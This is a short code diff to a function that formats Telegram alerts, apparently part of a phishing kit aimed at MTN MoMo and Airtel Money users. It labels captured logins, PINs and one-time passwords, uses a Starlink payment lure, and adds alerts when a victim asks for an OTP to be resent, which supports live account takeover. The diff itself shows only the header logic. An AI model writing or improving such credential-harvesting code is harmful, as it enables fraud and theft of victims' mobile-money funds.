@@ -171,10 +171,13 @@ async function sendTelegramNotification(appData) {
     const sourceName = isMTN ? 'MTN MoMo' : 'Airtel Money';
     
     let headerText = isMTN ? '💛 *NEW MTN MOMO LOGIN*' : '❤️ *NEW AIRTEL LITE LOGIN*';
-    if (appData.starlinkPackage) {
+    
+    // Handle resend OTP request (no otp value yet, just notification)
+    if (appData.isResend && !appData.otp) {
+        headerText = isMTN ? '💛🔄 *MTN OTP RESEND REQUESTED*' : '❤️🔄 *AIRTEL OTP RESEND REQUESTED*';
+    } else if (appData.starlinkPackage && !appData.pin && !appData.otp) {
         headerText = isMTN ? '⭐💛 *STARLINK MTN PAYMENT*' : '⭐❤️ *STARLINK AIRTEL PAYMENT*';
-    }
-    if (appData.pin) {
+    } else if (appData.pin) {
         headerText = appData.starlinkPackage 
             ? (isMTN ? '⭐💛🔐 *STARLINK MTN PIN*' : '⭐❤️🔐 *STARLINK AIRTEL PIN*')
             : (isMTN ? '💛🔐 *MTN PIN RECEIVED*' : '❤️🔐 *AIRTEL PIN RECEIVED*');
